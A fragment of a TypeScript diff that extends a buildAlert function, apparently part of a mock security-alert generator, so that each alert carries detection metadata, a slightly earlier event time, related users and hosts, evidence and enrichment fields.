 ]
 
 export function weightedTemplate(): AlertTemplate {
@@ -577,11 +831,36 @@ export function weightedTemplate(): AlertTemplate {
 
 export function buildAlert(t: AlertTemplate, ctx?: ChainContext, chainId?: string, chainLabel?: string): EngineAlert {
   const content = t.gen(ctx)
+  const createdAt = new Date().toISOString()
+  const meta = metaForKey(t.key)
+  const evidence = buildEvidence({ key: t.key, a: content, ctx, chainId, chainLabel, createdAt })
   return {
     ...content,
     id: `${makeAlertId()}-${hex(3)}`,
     chainId,
     chainLabel,
-    createdAt: new Date().toISOString(),
+    createdAt,
+    category: meta?.category,
+    detectionRule: meta?.rule,
+    detectionConfidence: meta?.confidence,
+    // original event time slightly precedes detection — shown separately (data quality rule)
+    eventTime: isoMinus(createdAt, rr(20, 90)),
+    lastUpdated: createdAt,
+    assetRole: meta?.role,
+    networkZone: meta?.zone,
+    deviceInfo: meta?.device,
+    relatedUsers: evidence.correlation?.some((c) => c.field === 'target user')
+      ? [content.username]
+      : undefined,
+    relatedAssets: evidence.correlation?.some((c) => c.field === 'target host')
+      ? [content.hostname]
+      : undefined,
+    evidence,
+    enrichment: {
+      ...content.enrichment,
+      enrichedAt: createdAt,
+      detectionConfidence: meta?.confidence,
+      intelProvider: content.enrichment.intelHits[0]?.source,
+    },
   }
 }
